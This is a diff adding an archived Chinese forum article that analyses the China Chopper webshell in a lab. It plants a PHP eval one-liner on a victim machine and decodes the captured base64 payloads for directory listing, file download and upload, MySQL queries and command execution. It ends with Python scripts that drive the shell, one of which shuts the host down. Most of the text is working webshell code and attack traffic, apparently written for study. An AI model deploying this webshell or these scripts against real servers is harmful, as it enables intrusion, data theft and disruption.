@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>菜刀工作原理分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>菜刀工作原理分析</h1>
+
+<div class="meta">
+
+作者：Woodisgood!
+
+<br>
+
+发布时间：2014-11-02 15:20:11
+
+<br>
+
+浏览：25053
+
+&nbsp;&nbsp;
+
+评论：45
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">菜刀工作原理分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-11-02 15:20:11</span>
+<span class="meta_comments"><a href="articles-28388.html#comments">45</a></span>
+                        <span class="meta_author"><a href="members-profile-6864.html" title="Woodisgood!" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Woodisgood!</a></span>
+                        <span class="meta_eyes">25053</span>
+                        <span class="meta_thumbs_up">12</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">环境：<br>
+1.&nbsp; &nbsp; &nbsp; &nbsp; xp1:192.168.110.132(受害机)<br>
+PHPnow 1.5.6 <br>
+Wireshark1.12.0<br>
+2.&nbsp; &nbsp; &nbsp; &nbsp; xp2:192.168.110.129(攻击机)<br>
+中国菜刀20100812<br>
+3.&nbsp; &nbsp; &nbsp; &nbsp; Kali:192.168.110.128<br>
+Python 2.7.3<br>
+过程<br>
+首先，我们在xp1中的web目录下写入一句话&lt;?php eval($_POST[‘wood’]);?&gt;，保存为1.php。<br>
+然后我们用菜刀连接上，并配置好数据库管理信息。<br>
+0x01目录管理<br>
+我们在xp1抓包获取如下信息：<div id="code6"><pre><code>POST /1.php HTTP/1.1<br>
+X-Forwarded-For: 199.1.88.29<br>
+Referer: http://192.168.110.132<br>
+Content-Type: application/x-www-form-urlencoded<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 744<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskRD1iYXNlNjRfZGVjb2RlKCRfUE9TVFsiejEiXSk7JEY9QG9wZW5kaXIoJEQpO2lmKCRGPT1OVUxMKXtlY2hvKCJFUlJPUjovLyBQYXRoIE5vdCBGb3VuZCBPciBObyBQZXJtaXNzaW9uISIpO31lbHNleyRNPU5VTEw7JEw9TlVMTDt3aGlsZSgkTj1AcmVhZGRpcigkRikpeyRQPSRELiIvIi4kTjskVD1AZGF0ZSgiWS1tLWQgSDppOnMiLEBmaWxlbXRpbWUoJFApKTtAJEU9c3Vic3RyKGJhc2VfY29udmVydChAZmlsZXBlcm1zKCRQKSwxMCw4KSwtNCk7JFI9Ilx0Ii4kVC4iXHQiLkBmaWxlc2l6ZSgkUCkuIlx0Ii4kRS4iCiI7aWYoQGlzX2RpcigkUCkpJE0uPSROLiIvIi4kUjtlbHNlICRMLj0kTi4kUjt9ZWNobyAkTS4kTDtAY2xvc2VkaXIoJEYpO307ZWNobygifDwtIik7ZGllKCk7&amp;z1=QzpcXFBIUG5vdy0xLjUuNi40MjM3NDkzNzM2XFxodGRvY3NcXA%3D%3D</code></pre></div>很明显是经过url编码，和base64编码，我们对其进行解码得到如下信息：<div id="code7"><pre><code>wood=@eval(base64_decode($_POST[z0]));<br>
+&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;//关闭错误信息显示，关闭执行时间限制，关闭魔术引号<br>
+$D=base64_decode($_POST["z1"]); <br>
+$F=@opendir($D);<br>
+if($F==NULL)<br>
+{<br>
+echo("ERROR:// Path Not Found Or No Permission!");<br>
+}<br>
+else<br>
+{<br>
+$M=NULL;$L=NULL;<br>
+while($N=@readdir($F))<br>
+{<br>
+$P=$D."/".$N;<br>
+$T=@date("Y-m-d H:i:s",@filemtime($P));<br>
+@$E=substr(base_convert(@fileperms($P),10,8),-4);<br>
+$R="\t".$T."\t".@filesize($P)."\t".$E."";<br>
+if(@is_dir($P))<br>
+$M.=$N."/".$R;<br>
+else <br>
+$L.=$N.$R;<br>
+}<br>
+echo $M.$L;<br>
+@closedir($F);<br>
+};<br>
+echo("|&lt;-");<br>
+die();<br>
+&amp;z1=C:\\PHPnow-1.5.6.4237493736\\htdocs\\</code></pre></div>0x02下载文件<br>
+我们从xp1上下载1.txt，其内容为test。<br>
+抓包信息：<div id="code8"><pre><code>POST /1.php HTTP/1.1<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Referer: http://192.168.110.132<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 472<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskRj1nZXRfbWFnaWNfcXVvdGVzX2dwYygpP3N0cmlwc2xhc2hlcygkX1BPU1RbInoxIl0pOiRfUE9TVFsiejEiXTskZnA9QGZvcGVuKCRGLCJyIik7aWYoQGZnZXRjKCRmcCkpe0BmY2xvc2UoJGZwKTtAcmVhZGZpbGUoJEYpO31lbHNle2VjaG8oIkVSUk9SOi8vIENhbiBOb3QgUmVhZCIpO307ZWNobygifDwtIik7ZGllKCk7&amp;z1=C%3A%5C%5CPHPnow-1.5.6.4237493736%5C%5Chtdocs%5C%5C1.txt</code></pre></div>同样解码后得到信息：<div id="code9"><pre><code>wood=@eval(base64_decode($_POST[z0]));<br>
+&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$F=get_magic_quotes_gpc()?stripslashes($_POST["z1"]):$_POST["z1"];<br>
+$fp=@fopen($F,"r");<br>
+if(@fgetc($fp))<br>
+{<br>
+@fclose($fp);@readfile($F);<br>
+}<br>
+else<br>
+{<br>
+echo("ERROR:// Can Not Read");<br>
+};<br>
+echo("|&lt;-");die();<br>
+&amp;z1=C:\\PHPnow-1.5.6.4237493736\\htdocs\\1.txt</code></pre></div>0x03上传文件<br>
+我们从xp2上传一个名为1.png的图片到xp1上。。<br>
+抓包信息如下：<div id="code10"><pre><code>POST /1.php HTTP/1.1<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Referer: http://192.168.110.132<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 210271<br>
+Cache-Control: no-cache<br>
+<br>
+&amp;wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskZj1iYXNlNjRfZGVjb2RlKCRfUE9TVFsiejEiXSk7JGM9JF9QT1NUWyJ6MiJdOyRjPXN0cl9yZXBsYWNlKCJcciIsIiIsJGMpOyRjPXN0cl9yZXBsYWNlKCJcbiIsIiIsJGMpOyRidWY9IiI7Zm9yKCRpPTA7JGk8c3RybGVuKCRjKTskaSs9MikkYnVmLj11cmxkZWNvZGUoIiUiLnN1YnN0cigkYywkaSwyKSk7ZWNobyhAZndyaXRlKGZvcGVuKCRmLCJ3IiksJGJ1Zik%2FIjEiOiIwIik7O2VjaG8oInw8LSIpO2RpZSgpOw%3D%3D&amp;z1=QzpcXFBIUG5vdy0xLjUuNi40MjM3NDkzNzM2XFxodGRvY3NcXDEucG5n&amp;z2=89504E470D0A1A0A0000000D49484452000000230000001E0802000000295F307D00000006624B474400FF00FF00FFA0BDA793000000097048597300000EC400000EC401952B0E1B0000010B494441544889EDD73D8A85301000E09924164230B1F2069E417B3B6FE921AC3C8057F014064104F3F70A415CF7EDEE5BF42D5B64BA8461BEFC1499A0F77E18064484B7459EE70080DEFBBAAEBDF7EF93DAB60500060094D26D4A29358EE3751511D33495521E27D971A094EAFB9E3106D7C2185396E57792738E31B66FF1F5BAD334CDF30C0094D22449E23876CE9DD2AE2E1F00B4D6555565590600EBBA364D13C7F1E7B41B24E75C14455B7544B4D63E4D23D7A5172348410A52908214A4FF28DDF0E61242B4D6CBB200C0BAAE5F353C37485114755DB7772C42889F25428831E6B712220A218E80318690F3BD7C90A4944551DCD5593E91ACB55B75CE39E7FC22B3C7E978F0CF7E000F64E0671AD7A7382D0000000049454E44AE426082</code></pre></div>解码得：<div id="code0"><pre><code class="php">&amp;wood=@eval(base64_decode($_POST[z0]));&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$f=base64_decode($_POST["z1"]);<br>
+$c=$_POST["z2"];<br>
+$c=str_replace("\r","",$c);<br>
+$c=str_replace("\n","",$c);<br>
+$buf="";<br>
+for($i=0;$i&lt;strlen($c);$i+=2)<br>
+$buf.=urldecode("%".substr($c,$i,2));<br>
+echo(@fwrite(fopen($f,"w"),$buf)?"1":"0");;<br>
+echo("|&lt;-");die();&amp;z1=C:\\PHPnow-1.5.6.4237493736\\htdocs\\1.png<br>
+&amp;z2=89504E470D0A1A0A0000000D49484452000000230000001E0802000000295F307D00000006624B474400FF00FF00FFA0BDA793000000097048597300000EC400000EC401952B0E1B0000010B494441544889EDD73D8A85301000E09924164230B1F2069E417B3B6FE921AC3C8057F014064104F3F70A415CF7EDEE5BF42D5B64BA8461BEFC1499A0F77E18064484B7459EE70080DEFBBAAEBDF7EF93DAB60500060094D26D4A29358EE3751511D33495521E27D971A094EAFB9E3106D7C2185396E57792738E31B66FF1F5BAD334CDF30C0094D22449E23876CE9DD2AE2E1F00B4D6555565590600EBBA364D13C7F1E7B41B24E75C14455B7544B4D63E4D23D7A5172348410A52908214A4FF28DDF0E61242B4D6CBB200C0BAAE5F353C37485114755DB7772C42889F25428831E6B712220A218E80318690F3BD7C90A4944551DCD5593E91ACB55B75CE39E7FC22B3C7E978F0CF7E000F64E0671AD7A7382D0000000049454E44AE426082z2=89504E470D0A1A0A0000000D49484452000000230000001E0802000000295F307D00000006624B474400FF00FF00FFA0BDA793000000097048597300000EC400000EC401952B0E1B0000010B494441544889EDD73D8A85301000E09924164230B1F2069E417B3B6FE921AC3C8057F014064104F3F70A415CF7EDEE5BF42D5B64BA8461BEFC1499A0F77E18064484B7459EE70080DEFBBAAEBDF7EF93DAB60500060094D26D4A29358EE3751511D33495521E27D971A094EAFB9E3106D7C2185396E57792738E31B66FF1F5BAD334CDF30C0094D22449E23876CE9DD2AE2E1F00B4D6555565590600EBBA364D13C7F1E7B41B24E75C14455B7544B4D63E4D23D7A5172348410A52908214A4FF28DDF0E61242B4D6CBB200C0BAAE5F353C37485114755DB7772C42889F25428831E6B712220A218E80318690F3BD7C90A4944551DCD5593E91ACB55B75CE39E7FC22B3C7E978F0CF7E000F64E0671AD7A7382D0000000049454E44AE426082//z2为文件的16进制内容</code></pre></div>0x04数据库管理<br>
+数据库dvwa,账号:root 密码:toor<br>
+<br>
+执行：SHOW TABLES FROM `dvwa`<br>
+抓包信息：<div id="code11"><pre><code>POST /1.php HTTP/1.1<br>
+X-Forwarded-For: 199.1.88.29<br>
+Referer: http://192.168.110.132<br>
+Content-Type: application/x-www-form-urlencoded<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 741<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskbT1nZXRfbWFnaWNfcXVvdGVzX2dwYygpOyRoc3Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejEiXSk6JF9QT1NUWyJ6MSJdOyR1c3I9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejIiXSk6JF9QT1NUWyJ6MiJdOyRwd2Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejMiXSk6JF9QT1NUWyJ6MyJdOyRkYm49JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejQiXSk6JF9QT1NUWyJ6NCJdOyRUPUBteXNxbF9jb25uZWN0KCRoc3QsJHVzciwkcHdkKTskcT1AbXlzcWxfcXVlcnkoIlNIT1cgVEFCTEVTIEZST00gYHskZGJufWAiKTt3aGlsZSgkcnM9QG15c3FsX2ZldGNoX3JvdygkcSkpe2VjaG8odHJpbSgkcnNbMF0pLmNocig5KSk7fUBteXNxbF9jbG9zZSgkVCk7O2VjaG8oInw8LSIpO2RpZSgpOw%3D%3D&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa</code></pre></div>解码：<div id="code1"><pre><code class="php">wood=@eval(base64_decode($_POST[z0]));&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$m=get_magic_quotes_gpc();$hst=$m?stripslashes($_POST["z1"]):$_POST["z1"];<br>
+$usr=$m?stripslashes($_POST["z2"]):$_POST["z2"];<br>
+$pwd=$m?stripslashes($_POST["z3"]):$_POST["z3"];<br>
+$dbn=$m?stripslashes($_POST["z4"]):$_POST["z4"];<br>
+$T=@mysql_connect($hst,$usr,$pwd);<br>
+$q=@mysql_query("SHOW TABLES FROM `{$dbn}`");<br>
+while($rs=@mysql_fetch_row($q))<br>
+{<br>
+echo(trim($rs[0]).chr(9));<br>
+}<br>
+@mysql_close($T);;echo("|&lt;-");<br>
+die();<br>
+&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa</code></pre></div>执行：SELECT * FROM `users` ORDER BY 1 DESC LIMIT 0,20<div id="code12"><pre><code>POST /1.php HTTP/1.1<br>
+X-Forwarded-For: 199.1.88.29<br>
+Referer: http://192.168.110.132<br>
+Content-Type: application/x-www-form-urlencoded<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 866<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskbT1nZXRfbWFnaWNfcXVvdGVzX2dwYygpOyRoc3Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejEiXSk6JF9QT1NUWyJ6MSJdOyR1c3I9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejIiXSk6JF9QT1NUWyJ6MiJdOyRwd2Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejMiXSk6JF9QT1NUWyJ6MyJdOyRkYm49JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejQiXSk6JF9QT1NUWyJ6NCJdOyR0YWI9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejUiXSk6JF9QT1NUWyJ6NSJdOyRUPUBteXNxbF9jb25uZWN0KCRoc3QsJHVzciwkcHdkKTtAbXlzcWxfc2VsZWN0X2RiKCRkYm4pOyRxPUBteXNxbF9xdWVyeSgiU0hPVyBDT0xVTU5TIEZST00gYHskdGFifWAiKTt3aGlsZSgkcnM9QG15c3FsX2ZldGNoX3JvdygkcSkpe2VjaG8odHJpbSgkcnNbMF0pLiIgKCIuJHJzWzFdLiIpIi5jaHIoOSkpO31AbXlzcWxfY2xvc2UoJFQpOztlY2hvKCJ8PC0iKTtkaWUoKTs%3D&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa&amp;z5=users</code></pre></div>解码：<div id="code2"><pre><code class="php">wood=@eval(base64_decode($_POST[z0]));&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$m=get_magic_quotes_gpc();$hst=$m?stripslashes($_POST["z1"]):$_POST["z1"];<br>
+$usr=$m?stripslashes($_POST["z2"]):$_POST["z2"];<br>
+$pwd=$m?stripslashes($_POST["z3"]):$_POST["z3"];<br>
+$dbn=$m?stripslashes($_POST["z4"]):$_POST["z4"];<br>
+$tab=$m?stripslashes($_POST["z5"]):$_POST["z5"];<br>
+$T=@mysql_connect($hst,$usr,$pwd);<br>
+@mysql_select_db($dbn);$q=@mysql_query("SHOW COLUMNS FROM `{$tab}`");<br>
+while($rs=@mysql_fetch_row($q)){echo(trim($rs[0])." (".$rs[1].")".chr(9));}@mysql_close($T);;<br>
+echo("|&lt;-");<br>
+die();<br>
+&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa&amp;z5=users</code></pre></div>执行：SELECT `user` FROM `users` ORDER BY 1 DESC LIMIT 0,10<div id="code13"><pre><code>POST /1.php HTTP/1.1<br>
+X-Forwarded-For: 199.1.88.29<br>
+Referer: http://192.168.110.132<br>
+Content-Type: application/x-www-form-urlencoded<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 1027<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskbT1nZXRfbWFnaWNfcXVvdGVzX2dwYygpOyRoc3Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejEiXSk6JF9QT1NUWyJ6MSJdOyR1c3I9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejIiXSk6JF9QT1NUWyJ6MiJdOyRwd2Q9JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejMiXSk6JF9QT1NUWyJ6MyJdOyRkYm49JG0%2Fc3RyaXBzbGFzaGVzKCRfUE9TVFsiejQiXSk6JF9QT1NUWyJ6NCJdOyRzcWw9YmFzZTY0X2RlY29kZSgkX1BPU1RbIno1Il0pOyRUPUBteXNxbF9jb25uZWN0KCRoc3QsJHVzciwkcHdkKTtAbXlzcWxfc2VsZWN0X2RiKCRkYm4pOyRxPUBteXNxbF9xdWVyeSgkc3FsKTskaT0wO3doaWxlKCRjb2w9QG15c3FsX2ZpZWxkX25hbWUoJHEsJGkpKXtlY2hvKCRjb2wuIlx0fFx0Iik7JGkrKzt9ZWNobygiXHJcbiIpO3doaWxlKCRycz1AbXlzcWxfZmV0Y2hfcm93KCRxKSl7Zm9yKCRjPTA7JGM8JGk7JGMrKyl7ZWNobyh0cmltKCRyc1skY10pKTtlY2hvKCJcdHxcdCIpO31lY2hvKCJcclxuIik7fUBteXNxbF9jbG9zZSgkVCk7O2VjaG8oInw8LSIpO2RpZSgpOw%3D%3D&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa&amp;z5=U0VMRUNUIGB1c2VyYCBGUk9NIGB1c2Vyc2AgT1JERVIgQlkgMSBERVNDIExJTUlUIDAsMTA%3D[/code="php"]解码：[code]wood=@eval(base64_decode($_POST[z0]));&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$m=get_magic_quotes_gpc();<br>
+$hst=$m?stripslashes($_POST["z1"]):$_POST["z1"];<br>
+$usr=$m?stripslashes($_POST["z2"]):$_POST["z2"];<br>
+$pwd=$m?stripslashes($_POST["z3"]):$_POST["z3"];<br>
+$dbn=$m?stripslashes($_POST["z4"]):$_POST["z4"];<br>
+$sql=base64_decode($_POST["z5"]);<br>
+$T=@mysql_connect($hst,$usr,$pwd);<br>
+@mysql_select_db($dbn);<br>
+$q=@mysql_query($sql);<br>
+$i=0;<br>
+while($col=@mysql_field_name($q,$i))<br>
+{<br>
+echo($col."\t|\t");<br>
+$i++;<br>
+}<br>
+echo("\r\n");<br>
+while($rs=@mysql_fetch_row($q))<br>
+{&nbsp; &nbsp; &nbsp; &nbsp; for($c=0;$c&lt;$i;$c++)<br>
+{&nbsp; &nbsp; &nbsp; &nbsp; echo(trim($rs[$c]));<br>
+echo("\t|\t");<br>
+}<br>
+echo("\r\n");<br>
+}<br>
+@mysql_close($T);;<br>
+echo("|&lt;-");die();<br>
+&amp;z1=localhost&amp;z2=root&amp;z3=toor&amp;z4=dvwa&amp;z5=SELECT `user` FROM `users` ORDER BY 1 DESC LIMIT 0,10</code></pre></div>0x05虚拟终端<br>
+我们在菜刀的虚拟终端中执行：whoami<br>
+抓包信息：<div id="code14"><pre><code>POST /1.php HTTP/1.1<br>
+X-Forwarded-For: 199.1.88.29<br>
+Referer: http://192.168.110.132<br>
+Content-Type: application/x-www-form-urlencoded<br>
+User-Agent: Mozilla/5.0 (Windows; Windows NT 5.1; en-US) Firefox/3.5.0<br>
+Host: 192.168.110.132<br>
+Content-Length: 550<br>
+Cache-Control: no-cache<br>
+<br>
+wood=@eval(base64_decode($_POST[z0]));&amp;z0=QGluaV9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b3Rlc19ydW50aW1lKDApO2VjaG8oIi0%2BfCIpOzskcD1iYXNlNjRfZGVjb2RlKCRfUE9TVFsiejEiXSk7JHM9YmFzZTY0X2RlY29kZSgkX1BPU1RbInoyIl0pOyRkPWRpcm5hbWUoJF9TRVJWRVJbIlNDUklQVF9GSUxFTkFNRSJdKTskYz1zdWJzdHIoJGQsMCwxKT09Ii8iPyItYyAneyRzfSciOiIvYyB7JHN9Ijskcj0ieyRwfSB7JGN9IjtAc3lzdGVtKCRyLiIgMj4mMSIpOztlY2hvKCJ8PC0iKTtkaWUoKTs%3D&amp;z1=Y21k&amp;z2=Y2QgL2QgIkM6XFBIUG5vdy0xLjUuNi40MjM3NDkzNzM2XGh0ZG9jc1wiJndob2FtaSZlY2hvIFtTXSZjZCZlY2hvIFtFXQ%3D%3D</code></pre></div>解码：<div id="code3"><pre><code class="php">wood=@eval(base64_decode($_POST[z0]));&amp;z0=@ini_set("display_errors","0");@set_time_limit(0);@set_magic_quotes_runtime(0);echo("-&gt;|");;<br>
+$p=base64_decode($_POST["z1"]);<br>
+$s=base64_decode($_POST["z2"]);<br>
+$d=dirname($_SERVER["SCRIPT_FILENAME"]);<br>
+$c=substr($d,0,1)=="/"?"-c '{$s}'":"/c {$s}";<br>
+$r="{$p} {$c}";<br>
+[url=https://www.t00ls.com/space-uid-5987.html]@system[/url]($r." 2&gt;&amp;1");;<br>
+echo("|&lt;-");<br>
+die();<br>
+&amp;z1=cmd&amp;z2=cd /d "C:\PHPnow-1.5.6.4237493736\htdocs\"&amp;whoami&amp;echo [S]&amp;cd&amp;echo [E]</code></pre></div>分析<br>
+通过上面的信息我们可以发现，菜刀是通过发送base64编码过后的php命令来实现操作的，<br>
+那么我们自然可以去模拟菜刀的功能，下面我用2个python脚本实现。<br>
+dir.py：<div id="code4"><pre><code class="python">import urllib<br>
+params =urllib.urlencode({"wood":"@eval(base64_decode($_POST[z0]));","z0":"QGlua<br>
+V9zZXQoImRpc3BsYXlfZXJyb3JzIiwiMCIpO0BzZXRfdGltZV9saW1pdCgwKTtAc2V0X21hZ2ljX3F1b<br>
+3Rlc19ydW50aW1lKDApO2VjaG8oIi0+fCIpOzskRD1iYXNlNjRfZGVjb2RlKCRfUE9TVFsiejEiXSk7J<br>
+EY9QG9wZW5kaXIoJEQpO2lmKCRGPT1OVUxMKXtlY2hvKCJFUlJPUjovLyBQYXRoIE5vdCBGb3VuZCBPc<br>
+iBObyBQZXJtaXNzaW9uISIpO31lbHNleyRNPU5VTEw7JEw9TlVMTDt3aGlsZSgkTj1AcmVhZGRpcigkR<br>
+ikpeyRQPSRELiIvIi4kTjskVD1AZGF0ZSgiWS1tLWQgSDppOnMiLEBmaWxlbXRpbWUoJFApKTtAJEU9c<br>
+3Vic3RyKGJhc2VfY29udmVydChAZmlsZXBlcm1zKCRQKSwxMCw4KSwtNCk7JFI9Ilx0Ii4kVC4iXHQiL<br>
+kBmaWxlc2l6ZSgkUCkuIlx0Ii4kRS4iCiI7aWYoQGlzX2RpcigkUCkpJE0uPSROLiIvIi4kUjtlbHNlI<br>
+CRMLj0kTi4kUjt9ZWNobyAkTS4kTDtAY2xvc2VkaXIoJEYpO307ZWNobygifDwtIik7ZGllKCk7","z1<br>
+":"QzpcXFBIUG5vdy0xLjUuNi40MjM3NDkzNzM2XFxodGRvY3NcXA=="})<br>
+f = urllib.urlopen("http://192.168.110.132/1.php",params)<br>
+print f.read()</code></pre></div>shutdown.py:<div id="code5"><pre><code class="python">import urllib<br>
+params = urllib.urlencode({"wood":"@eval(base64_decode($_POST[z0]));","z0":"ZWNo<br>
+byBgc2h1dGRvd24gLXMgLXQgMGA7"})<br>
+f = urllib.urlopen("http://192.168.110.132/1.php",params)<br>
+f.read()</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6864.html"><span>Woodisgood!</span></a><span class="posts">13篇文章</span><span class="posts">191篇回复</span><span class="verify"><img src="/images/certification.png" alt="成都信息工程学院 信息安全专业 学生" title="成都信息工程学院 信息安全专业 学生"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
